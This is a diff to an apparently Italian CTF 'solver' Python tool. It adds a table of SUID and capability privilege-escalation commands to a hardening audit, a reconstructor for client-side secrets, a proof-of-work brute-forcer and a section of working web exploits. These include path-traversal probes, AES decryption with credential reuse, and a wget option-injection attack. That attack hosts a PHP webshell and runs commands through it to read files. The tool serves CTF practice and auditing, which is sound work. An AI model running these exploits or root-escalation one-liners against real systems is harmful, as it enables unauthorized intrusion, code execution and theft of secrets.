+    "env": "env /bin/sh -p",
+    "tar": "tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh",
+    "zip": "zip /tmp/x.zip /etc/hosts -T -TT 'sh -c /bin/sh'",
+    "sed": "sed -n '1e exec sh -p 1>&0' /etc/hosts",
+    "ed": "ed /etc/hosts  ->  !/bin/sh -p",
+    "cp": "cp: sovrascrivi /etc/passwd o una chiave (write-as-root)",
+    "dd": "dd: scrivi un file come root (es. /etc/passwd)",
+    "tee": "echo '...' | tee -a /etc/sudoers  (scrivi come root)",
+    "gdb": "gdb -nx -ex 'python import os;os.setuid(0)' -ex '!sh -p' -ex quit",
+    "make": "make -s --eval='x:;\\t-/bin/sh -p 1>&0'",
+    "systemctl": "systemctl (SUID): unit con ExecStart=/bin/sh -c '...'  -> root",
+}
+_GTFO_CAP = {           # capability -> perche' e' privesc
+    "cap_setuid": "setuid(0) poi shell: il binario puo' diventare root",
+    "cap_dac_override": "legge/scrive QUALUNQUE file ignorando i permessi (es. /etc/shadow)",
+    "cap_dac_read_search": "legge qualunque file (es. /etc/shadow, chiavi)",
+    "cap_sys_admin": "mount/namespace: privesc completa",
+    "cap_sys_ptrace": "inietta codice in processi root",
+    "cap_sys_module": "carica moduli kernel: root",
+    "cap_chown": "cambia proprietario di file sensibili",
+    "cap_fowner": "ignora i controlli di proprieta' sui file",
+}
+
+
 def harden_audit():
     """Audit read-only della postura di sicurezza (stile linpeas/LinEnum/Lynis,
     solo stdlib): SUID/SGID, world-writable, regole sudo, porte in ascolto,
@@ -3825,6 +5164,28 @@ def harden_audit():
         print("=== " + title + " ===")
         print(out if out else "(nulla / non disponibile)")
         print()
+
+    # cross-reference OFFLINE con GTFOBins: quali SUID/caps trovati bucano davvero a root
+    suid = sh("find / -xdev -type f -perm -4000 2>/dev/null")
+    hot = [(ln.strip(), _GTFO[os.path.basename(ln.strip())])
+           for ln in suid.splitlines() if os.path.basename(ln.strip()) in _GTFO]
+    print("=== SUID SFRUTTABILI a root (GTFOBins offline) ===")
+    if hot:
+        print("  privesc nota -> se non servono, togli il bit:  sudo chmod u-s <file>")
+        for path, ex in hot:
+            print(f"  [!] {path}\n      {ex}")
+    else:
+        print("  nessun SUID notoriamente sfruttabile tra quelli trovati.")
+    print()
+    caps = sh("command -v getcap >/dev/null && getcap -r / 2>/dev/null")
+    hotc = [(ln.strip(), c, why) for ln in caps.splitlines()
+            for c, why in _GTFO_CAP.items() if c in ln.lower()]
+    if hotc:
+        print("=== CAPABILITIES pericolose (offline) ===")
+        print("  privesc nota -> rimuovi la cap:  sudo setcap -r <file>")
+        for path, c, why in hotc:
+            print(f"  [!] {path}\n      {c}: {why}")
+        print()
     print("[fine audit]")
 
 
@@ -3863,13 +5224,27 @@ def t_harden(topic=None):
             harden_audit()
         elif c == "g":
             _es_list()
-            s = ask("\n numero esercizio (a=tutti, 0=annulla) > ")
+            s = ask("\n numero esercizio, oppure INCOLLA il testo della consegna "
+                    "(a=tutti, 0=annulla) > ")
             if s == "a":
                 for i in range(len(ESERCIZI)):
                     gen_esercizio(i)
             elif s.isdigit() and 1 <= int(s) <= len(ESERCIZI):
                 fn = gen_esercizio(int(s) - 1)
                 _es_edit_menu(fn)
+            elif s and s != "0":                  # testo libero -> matcher
+                hits = harden_match(s)
+                if not hits:
+                    print("  nessun esercizio pertinente: menu 3 (SCENARI) per lo scheletro generico.")
+                else:
+                    print("\n  esercizi piu' pertinenti alla consegna:")
+                    for sc, i, title, fn in hits:
+                        print(f"   [{i + 1:>2}] {title}   (match {sc})")
+                    pick = ask(f"\n numero da generare (Invio = il migliore [{hits[0][1] + 1}], 0=annulla) > ")
+                    idx = (int(pick) - 1) if pick.isdigit() and 1 <= int(pick) <= len(ESERCIZI) else (
+                        hits[0][1] if pick in ("", None) else None)
+                    if idx is not None:
+                        _es_edit_menu(gen_esercizio(idx))
         elif c == "a":
             _harden_show(keys)
         elif c == "t":
@@ -4242,7 +5617,7 @@ _SRC_PATTERNS = [
     r'(?i)(execute\(|executemany\(|cursor\.|\bquery\(|SELECT\s+.+\s+FROM)')),
  ("SSTI (template)", 2, re.compile(
     r'(?i)(render_template_string|Template\(|env\.from_string|\{\{.{1,40}\}\})')),
- ("confronto debole / magic hash", 2, re.compile(r'(==\s*md5\(|md5\([^)]*\)\s*==|strcmp\()')),
+ ("confronto debole / magic hash", 2, re.compile(r'(==\s*(?:substr\(\s*)?md5\(|md5\([^)]*\)\s*==|strcmp\()')),
  ("rotta / endpoint", 3, re.compile(
     r'(?i)(@\w+\.(?:route|get|post|put|delete)\s*\(|app\.(?:get|post|put|delete|use)\s*\('
     r'|router\.(?:get|post|put|delete)\s*\(|Route::(?:get|post|put|delete)\s*\()')),
@@ -4254,6 +5629,84 @@ _SRC_PATTERNS = [
     r'|session\[[\'"](?:user|role|admin)[\'"]\])')),
 ]
 _SQL_CONCAT = re.compile(r'''(\+|%[sd(]|\.format\(|f['"]|\$\{|\$\w+|\.\s*$)''')
+
+def _eval_const(expr):
+    """Valuta un'espressione aritmetica di SOLE costanti con la stessa semantica del JS
+    (^ = XOR, / = divisione float; stessa precedenza di operatori in Python e JS). Solo
+    ast, mai eval/exec. Ritorna un numero o None. Deterministico e lecito."""
+    import ast, operator
+    ops = {ast.Add: operator.add, ast.Sub: operator.sub, ast.Mult: operator.mul,
+           ast.Div: operator.truediv, ast.Mod: operator.mod, ast.FloorDiv: operator.floordiv,
+           ast.BitXor: operator.xor, ast.BitOr: operator.or_, ast.BitAnd: operator.and_,
+           ast.LShift: operator.lshift, ast.RShift: operator.rshift, ast.Pow: operator.pow}
+    try:
+        node = ast.parse(expr.strip(), mode="eval").body
+    except Exception:
+        return None
+
+    def ev(n):
+        if isinstance(n, ast.Constant) and isinstance(n.value, (int, float)):
+            return n.value
+        if isinstance(n, ast.UnaryOp) and isinstance(n.op, (ast.UAdd, ast.USub)):
+            v = ev(n.operand)
+            return None if v is None else (v if isinstance(n.op, ast.UAdd) else -v)
+        if isinstance(n, ast.BinOp) and type(n.op) in ops:
+            a, b = ev(n.left), ev(n.right)
+            if a is None or b is None:
+                return None
+            try:
+                return ops[type(n.op)](a, b)
+            except Exception:                         # es. XOR su float -> non un char valido
+                return None
+        return None
+    return ev(node)
+
+
+def _trim_expr(expr):
+    """Taglia l'espressione alla PRIMA parentesi non bilanciata (la chiusura dell'if),
+    mantenendo le parentesi interne bilanciate; si ferma anche a ; { o a capo."""
+    depth, out = 0, []
+    for ch in expr:
+        if ch in ";{\n":
+            break
+        if ch == "(":
+            depth += 1
+        elif ch == ")":
+            if depth == 0:
+                break
+            depth -= 1
+        out.append(ch)
+    return "".join(out).strip()
+
+
+def _reconstruct_charcode_secrets(text):
+    """Segreto validato LATO CLIENT: confronti 't.charCodeAt(i) === <aritmetica costante>'
+    rivelano il codice ASCII di ogni carattere. Ricostruisce la/le stringhe (token/UUID),
+    raggruppando per variabile confrontata. Generale: niente valori hardcodati, tutto dal
+    JS di QUESTO sito; un segreto validato nel browser non e' un segreto."""
+    byvar = {}
+    for clause in re.split(r'&&|\|\|', text or ""):
+        m = re.search(r'(\w+)\s*\.\s*charCodeAt\s*\(\s*(\d+)\s*\)\s*(?:===|!==|==|!=)\s*(.+)',
+                      clause, re.S)
+        if not m:
+            continue
+        idx = int(m.group(2))
+        if idx > 512:
+            continue
+        v = _eval_const(_trim_expr(m.group(3)))
+        if v is None:
+            continue
+        iv = int(round(v))
+        if abs(v - iv) > 1e-6 or not (32 <= iv < 0x110000):   # solo caratteri stampabili
+            continue
+        byvar.setdefault(m.group(1), {})[idx] = chr(iv)
+    out = []
+    for chars in byvar.values():
+        if len(chars) < 3:                            # evita falsi positivi su 1-2 char
+            continue
+        out.append("".join(chars.get(i, "?") for i in range(max(chars) + 1)))
+    return out
+
 
 def _scan_source(files):
     """-> {etichetta: [(prio, file, lineno, riga)]}. Una sola passata per riga."""
@@ -4272,6 +5725,10 @@ def _scan_source(files):
         m = re.search(r'''[:=]\s*[\'"]([^\'"\n]{3,})[\'"]''', line)
         if m:
             _SRC_SECRETS.add(m.group(1))
+    for sec in _reconstruct_charcode_secrets("\n".join(files.values())):  # segreto validato client-side
+        _SRC_SECRETS.add(sec)                                 # -> riuso attivo (login/token/bearer)
+        res.setdefault("SECRET / client-side (charCodeAt)", []).append(
+            (1, "(client-js)", 0, "segreto ricostruito dai confronti charCodeAt: " + sec))
     return res
 
 def _print_source(res, files):
@@ -4288,6 +5745,7 @@ def _print_source(res, files):
     tips = [
         ("FLAG in chiaro", "la flag e' NEL sorgente (sopra): copiala."),
         ("SECRET / chiave", "secret trovato -> forgia il token: ./solver jwt  oppure  ./solver cookie"),
+        ("SECRET / client-side (charCodeAt)", "il segreto e' validato NEL BROWSER -> ricostruito sopra: inviane il valore al parametro token/password (gia' provato nel riuso attivo)."),
         ("schema Proof-of-Work", "schema PoW esplicito -> ./solver oob lo risolve (stesso endswith/startswith)."),
         ("SQL (possibile SQLi)", "query con input -> ./solver sqli '<url>?<param>=1'"),
         ("RCE / deserializzazione", "sink RCE/deser -> command injection / gadget chain sul campo che ci arriva."),
@@ -4319,7 +5777,262 @@ def t_source(path=None):
     _print_source(_scan_source(files), files)
 
 
+def t_pow(prefix=None, algo="md5", nbytes="20"):
+    """Proof-of-work (gate dei servizi 'nc' OliCyber): trova una stringa il cui hash in
+    hex INIZIA col prefisso dato, e la stampa in hex (come il pow.py). Deterministico, no-IA.
+    Uso: ./solver pow <prefisso-hex> [md5|sha1|sha256] [nbyte]. Esempi di consegna gestiti:
+    'give me X: md5(X) starts with 0a1b' -> ./solver pow 0a1b"""
+    if not prefix:
+        print("  uso: ./solver pow <prefisso-hex> [md5|sha1|sha256] [nbyte]")
+        print("  es:  ./solver pow 00abc        (trova s: md5(s) inizia con 00abc)")
+        return
+    algo = algo.lower()
+    if algo not in ("md5", "sha1", "sha256", "sha512"):
+        print(f"  algoritmo non supportato: {algo} (usa md5|sha1|sha256|sha512)")
+        return
+    prefix = prefix.lower().strip()
+    if not re.fullmatch(r'[0-9a-f]+', prefix):
+        print("  il prefisso deve essere esadecimale (0-9a-f)")
+        return
+    try:
+        nb = max(1, int(nbytes))
+    except ValueError:
+        nb = 20
+    h = getattr(hashlib, algo)
+    print(f"[*] cerco {algo}(s) con hex che inizia per '{prefix}' ({len(prefix)*4} bit) ...")
+    tries = 0
+    while True:
+        s = os.urandom(nb)
+        tries += 1
+        d = h(s).hexdigest()
+        if d.startswith(prefix):
+            print(f"  String (hex): {s.hex()}")
+            print(f"  {algo}:       {d}")
+            print(f"  (trovata in {tries} tentativi; invia la String al servizio)")
+            return s.hex()
+
+
+# ============================================================================
+# SEZIONE OVERFIT (casi specifici) — QUARANTENA, FUORI dal motore generale.
+# NIENTE di qui entra in _auto_solve: la generalizzazione del solver resta pulita.
+# Ultima risorsa quando l'autosolve generale non trova la flag: prova UNO A UNO
+# exploit legati a una FORMA-DI-CHALLENGE nota. Restano leciti: Python stdlib,
+# deterministici, nessuna comunicazione, e MAI una flag hardcodata (la flag si
+# recupera a runtime dalla risposta del sito). E' ammesso un valore/pattern specifico
+# (es. un path di traversal o una parola-chiave da provare), mai il segreto/flag.
+# Per aggiungere un caso:  @overfit("nome", "cosa prova") def _of_x(url, grab): ...
+# ============================================================================
+OVERFIT = []
+
+
+def overfit(name, desc):
+    def deco(fn):
+        OVERFIT.append((name, desc, fn))
+        return fn
+    return deco
+
+
+@overfit("array-param LFI", "parametro passato come ARRAY (id[]=../../flag) per aggirare un "
+         "filtro che scorre i caratteri; flag spesso dentro <img src=data:...;base64,>")
+def _of_array_lfi(url, grab):
+    base = url.split("?")[0].rstrip("/")
+    key = "id"
+    m = re.search(r'[?&](\w+)=', url)
+    if m:
+        key = m.group(1)
+    bases = list(dict.fromkeys([base, urllib.parse.urljoin(base + "/", "nft")]))
+    for b in bases:
+        for depth in range(1, 7):
+            u = b + "?" + urllib.parse.urlencode({key + "[]": "../" * depth + "flag"})
+            _, _, bb, _ = http(u, note="overfit array-lfi", timeout=8)
+            bb = bb or ""
+            grab(bb, "overfit array-lfi")
+            for blob in re.findall(r'data:[^;,]*;base64,\s*([A-Za-z0-9+/=]+)', bb):
+                try:
+                    grab(base64.b64decode(blob + "===").decode("utf-8", "replace"), "overfit array-lfi b64")
+                except Exception:
+                    pass
+
+
+@overfit("say-the-word", "un form/param sblocca la flag con un VALORE atteso: prova una piccola "
+         "wordlist di parole-trigger sui campi del form E su nomi-param dall'hostname (es. 'gabibbo says')")
+def _of_say_the_word(url, grab):
+    words = ["angry", "admin", "yes", "true", "si", "ok", "please", "flag", "arrabbiato",
+             "happy", "sad", "1", "on", "enable", "open"]
+    inv = inventory(crawl(url)[0])
+    for f in inv["forms"]:                            # 1) via form rilevati
+        names = [n for n, ty, _ in f["fields"] if n and ty not in ("submit", "button", "reset", "image", "file")]
+        if not names or len(names) > 3:
+            continue
+        base = {n: v for n, _, v in f["fields"]}
+        for w in words:
+            _, _, bb, _ = _submit(f, dict(base, **{n: w for n in names}), f"overfit say '{w}'")
+            grab(bb or "", f"overfit say-the-word form '{w}'")
+    base_url = url.split("?")[0]                       # 2) raw POST/GET su nomi-param candidati
+    host = urllib.parse.urlsplit(url).hostname or ""
+    host_tokens = re.findall(r'[a-z]{3,}', host.split(".")[0])
+    params = list(dict.fromkeys(host_tokens + ["say", "word", "mood", "answer", "msg",
+                                               "cmd", "action", "input", "v", "q", "name"]))
+    for p in params:
+        for w in words:
+            _, _, bb, _ = http(base_url, data={p: w}, note=f"overfit say {p}={w}", timeout=6)
+            grab(bb or "", f"overfit say-the-word {p}={w}")
+
+
+@overfit("client-AES (openssl)", "blob AES 'Salted__' (U2FsdGVkX1...) cifrato lato client con "
+         "CryptoJS e passphrase: decifra OGNI blob x OGNI stringa del JS con l'openssl locale "
+         "(2 round: segreto cifrato con un altro segreto), poi riusa i segreti come password")
+def _of_client_aes(url, grab):
+    import subprocess, shutil
+    if not shutil.which("openssl"):
+        print("     (openssl non in PATH: salto)")
+        return
+    base = url.split("?")[0]
+    host = urllib.parse.urlsplit(url).hostname
+    _, _, home, _ = http(url, note="overfit client-aes: pagina", timeout=8)
+    texts = [home or ""]
+    for js in re.findall(r'src="([^"]+\.js[^"]*)"', home or ""):
+        if js.startswith("http") and urllib.parse.urlsplit(js).hostname != host:
+            continue                                     # solo same-origin (no CDN crypto-js)
+        _, _, jb, _ = http(urllib.parse.urljoin(base, js), note=f"overfit client-aes: {js}", timeout=8)
+        texts.append(jb or "")
+    blob = "\n".join(texts)
+    blobs = list(dict.fromkeys(re.findall(r'U2FsdGVkX1[A-Za-z0-9+/=]{16,}', blob)))
+    if not blobs:
+        return
+    keys = list(dict.fromkeys(re.findall(r"""['"]([ -~]{5,48})['"]""", blob)))[:400]  # cap
+
+    def dec(b, k):
+        for algo in ("aes-256-cbc", "aes-128-cbc"):
+            try:
+                out = subprocess.run(["openssl", "enc", "-" + algo, "-d", "-a", "-md", "md5",
+                                      "-pass", "pass:" + k], input=(b + "\n").encode(),
+                                     capture_output=True, timeout=5).stdout
+                s = out.decode("utf-8", "ignore").strip()
+                if not s or any(not (31 < ord(c) < 127 or c in "\t\n\r") for c in s):
+                    continue
+                # anti-rumore: flag-like, OPPURE password plausibile (>=8 char, solo set credibile)
+                ok_pw = len(s) >= 8 and all(c.isalnum() or c in "_-!?.@#$+=" for c in s)
+                if "flag{" in s.lower() or ("{" in s and "}" in s) or ok_pw:
+                    return s
+            except Exception:
+                pass
+        return None
+
+    found, pool = set(), list(keys)
+    for _round in range(2):                              # round 2: la flag puo' essere cifrata con un segreto del round 1
+        new = []
+        for b in blobs:
+            for k in pool:
+                s = dec(b, k)
+                if s and s not in found:
+                    found.add(s); new.append(s)
+                    print(f"     [openssl] decifrato: {s!r}")
+                    grab(s, "overfit client-aes")
+        if not new:
+            break
+        pool = new
+    for s in found:                                      # i segreti recuperati come password su un login
+        _, _, bb, _ = http(base, data={"password": s, "username": "admin"}, note="overfit client-aes login", timeout=6)
+        grab(bb or "", "overfit client-aes login")
+
+
+@overfit("wget -i option-injection", "upload 'scarica da URL' con wget, filtro charset+.jpg ma "
+         "SENZA spazi: '-ifile.jpg' = 'wget -i file.jpg' scarica gli URL scritti DENTRO il file "
+         "(non filtrati) -> webshell PHP -> RCE -> flag. Ospita i payload con un http.server stdlib "
+         "(il target deve raggiungerti; se e' remoto esporta WGET_OOB=<base-url-pubblica>).")
+def _of_wget_iopt(url, grab):
+    import os as _os, socket, threading
+    from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+    host = urllib.parse.urlsplit(url).hostname
+    SHELL = b'<?php system($_GET["c"]); ?>'
+    oob = _os.environ.get("WGET_OOB", "").rstrip("/")
+    srv, hits = None, []
+    if oob:
+        base = oob                                       # payload gia' ospitati dall'utente
+    else:
+        files = {"/sol.php": SHELL, "/payload.jpg": b""}
+        class H(BaseHTTPRequestHandler):
+            def log_message(self, *a): pass
+            def do_GET(self):
+                hits.append(self.path)
+                d = files.get(self.path.split("?")[0])
+                self.send_response(200 if d is not None else 404)
+                self.end_headers()
+                if d is not None:
+                    self.wfile.write(d)
+        srv = ThreadingHTTPServer(("0.0.0.0", 0), H)
+        port = srv.server_address[1]
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        try:
+            s.connect((host, 80)); ip = s.getsockname()[0]
+        finally:
+            s.close()
+        base = f"http://{ip}:{port}"
+        files["/payload.jpg"] = (base + "/sol.php\n").encode()   # cosa scarichera' wget -i
+        threading.Thread(target=srv.serve_forever, daemon=True).start()
+        print(f"     [oob] servo i payload su {base} (il target deve raggiungermi; se remoto: WGET_OOB=<url pubblico>)")
+    try:
+        inv = inventory(crawl(url)[0])
+        form = next((f for f in inv["forms"] if [n for n, ty, _ in f["fields"] if ty in ("text", "")]), None)
+        if not form:
+            return
+        field = next(n for n, ty, _ in form["fields"] if ty in ("text", ""))
+        base_data = {n: v for n, _, v in form["fields"]}
+        _, _, b1, _ = _submit(form, dict(base_data, **{field: base + "/payload.jpg"}), "overfit wget step1")
+        m = re.search(r'uploads/[a-f0-9]+/', b1 or "")   # la cartella e' nel link della risposta
+        if not m:
+            return
+        updir = m.group(0)
+        _submit(form, dict(base_data, **{field: "-ipayload.jpg"}), "overfit wget step2")        # wget -i -> shell
+        if srv and not hits:
+            print("     [oob] il target non mi ha contattato: non mi raggiunge. Ospita i payload su un "
+                  "URL pubblico e rilancia con WGET_OOB=<base>")
+        shell = urllib.parse.urljoin(url, updir + "sol.php")
+        for cmd in ("cat /flag.txt", "cat /flag",
+                    "find / -maxdepth 4 -iname 'flag*' -type f -exec cat {} + 2>/dev/null"):
+            _, _, out, _ = http(shell + "?" + urllib.parse.urlencode({"c": cmd}), note=f"overfit wget RCE: {cmd}", timeout=8)
+            grab(out or "", "overfit wget-i RCE")
+    finally:
+        if srv:
+            srv.shutdown()
+
+
+def _overfit_run(url, got):
+    """Esegue gli handler OVERFIT UNO A UNO sul medesimo 'got', fermandosi alla prima flag.
+    Condiviso da t_overfit (comando diretto) e dalla cascata automatica di t_auto."""
+    grab = _grab(got)
+    for name, desc, fn in OVERFIT:
+        print(f"  -- overfit '{name}': {desc}")
+        try:
+            fn(url, grab)
+        except Exception as e:
+            print(f"     (saltato: {e})")
+        if got:
+            print(f"\n  [OVERFIT] FLAG dal caso '{name}'")
+            return True
+    return False
+
+
+def t_overfit(url=None):
+    """QUARANTENA / ultima risorsa: prova gli exploit per-forma-di-challenge NOTA, uno a uno.
+    Da usare quando './solver auto' non trova la flag su una CTF ostica. NIENTE di qui e'
+    generale: ogni handler mira a una forma specifica. Lecito (stdlib, no-IA, nessuna flag
+    hardcodata). Aggiungi nuovi casi nella sezione OVERFIT."""
+    url = url if url is not None else ask("URL: ")
+    if not url:
+        return
+    if not re.match(r'^https?://', url):
+        url = "http://" + url
+    got = set()
+    print(f"\n  [OVERFIT] {len(OVERFIT)} casi specifici, provati UNO A UNO su {url}\n")
+    if not _overfit_run(url, got):
+        print("\n  nessun caso specifico ha funzionato: e' una forma nuova. Aggiungi un handler")
+        print("  nella sezione OVERFIT del solver (@overfit) e riprova.")
+
+
 TOOLS = [
+    ("pow", "Proof-of-work: stringa con hash(hex) che inizia per PREFISSO (md5/sha1/sha256)", t_pow),
     ("auto", "Analisi automatica completa (URL -> tutto)", t_auto),
     ("source", "Analizza il SORGENTE allegato (statico, no-IA): flag/secret/rotte/sink", t_source),
     ("sqli", "SQL Injection", t_sqli),
@@ -4343,6 +6056,7 @@ TOOLS = [
     ("harden", "Hardening sistema (sezione dedicata)", t_harden),
     ("audit", "Audit hardening read-only (SUID/sudo/porte/docker)", harden_audit),
     ("scenari", "Scenari non coperti: genera script-base guidato (web+hardening)", t_scenari),
+    ("overfit", "QUARANTENA: prova exploit per-challenge NOTA uno a uno (ultima risorsa)", t_overfit),
 ]
 CLI = {name: fn for name, _, fn in TOOLS}
 LABEL = {name: label for name, label, _ in TOOLS}
@@ -4367,10 +6081,12 @@ HINTS = {
     "brute": "login o PIN: prova una lista / tutti i PIN",
     "race": "la stessa azione ripetuta in parallelo (race condition)",
     "oob": "challenge 'bot visita il tuo link': risolve la POW, sceglie da solo dove far arrivare il bot (listener locale se stessa rete, altrimenti webhook.site), invia l'URL e aspetta la flag",
+    "pow": "gate proof-of-work (servizi 'nc'): trova la stringa con hash(hex) che inizia col prefisso richiesto. Es: ./solver pow 00abc [md5|sha1|sha256]",
     "decode": "stringa codificata (base64 annidato, hex, rot13, url)",
     "harden": "esercizi di hardening: comandi Debian + GENERA lo script bash di consegna (g)",
     "audit": "fotografa la sicurezza del sistema (SUID, sudo, porte, docker...) senza toccare nulla",
     "scenari": "tecnica non tra gli automatici? genera uno script-base guidato da adattare",
+    "overfit": "l'autosolve generale ha fallito su una CTF ostica? prova gli exploit per-forma-nota uno a uno (quarantena, non generale)",
 }
 
 # menu raggruppato per categoria
@@ -4379,9 +6095,10 @@ GROUPS = [
     ("Injection", ["sqli", "cmdi", "lfi"]),
     ("SSRF / XSS / CSRF", ["ssrf", "xss", "csrf"]),
     ("Sessioni e token", ["cookie", "jwt"]),
-    ("Logica, richieste, brute", ["req", "redir", "brute", "race", "oob", "decode"]),
+    ("Logica, richieste, brute", ["req", "redir", "brute", "race", "oob", "pow", "decode"]),
     ("Hardening di sistema", ["harden", "audit"]),
     ("Scenari non coperti (script-base guidati)", ["scenari"]),
+    ("Ultima risorsa (casi specifici, fuori dal motore generale)", ["overfit"]),
 ]
 
 
@@ -4472,9 +6189,22 @@ if __name__ == "__main__":
             if name == "es":   # genera lo script di consegna di un esercizio hardening
                 if len(sys.argv) > 2 and sys.argv[2].isdigit() and 1 <= int(sys.argv[2]) <= len(ESERCIZI):
                     gen_esercizio(int(sys.argv[2]) - 1)
+                elif len(sys.argv) > 2:            # testo libero: incolla la consegna -> script giusto
+                    q = " ".join(sys.argv[2:])
+                    hits = harden_match(q)
+                    if not hits:
+                        print("  nessun esercizio pertinente: usa  ./solver scenari  per lo scheletro generico.")
+                        _es_list()
+                    else:
+                        print(f"\n  consegna: {q!r}\n  esercizi piu' pertinenti:")
+                        for s, i, title, fn in hits:
+                            print(f"   [{i + 1:>2}] {title}   (match {s})  -> {fn}")
+                        print(f"\n  genero il migliore ([{hits[0][1] + 1}] {hits[0][3]}):\n")
+                        gen_esercizio(hits[0][1])
                 else:
                     _es_list()
-                    print("\n  uso: ./solver es <numero>   (scrive esNN_*.sh nella cartella)")
+                    print("\n  uso: ./solver es <numero>    (scrive esNN_*.sh)")
+                    print("       ./solver es <testo consegna>   (trova e genera lo script giusto)")
                 sys.exit(0)
             if name not in CLI and (re.match(r'^https?://', name) or "." in name or ":" in name):
                 # ./solver <url> [allegato]   (il path del sorgente subito dopo l'URL)
@@ -4485,7 +6215,7 @@ if __name__ == "__main__":
                 usage()
                 sys.exit(2)
             fn(*sys.argv[2:])
-            if fn not in (t_auto, t_harden, harden_audit, t_scenari):   # questi gestiscono il TRACE da se'
+            if fn not in (t_auto, t_harden, harden_audit, t_scenari, t_pow):   # questi gestiscono il TRACE da se'
                 dump_trace()
         else:
             home()
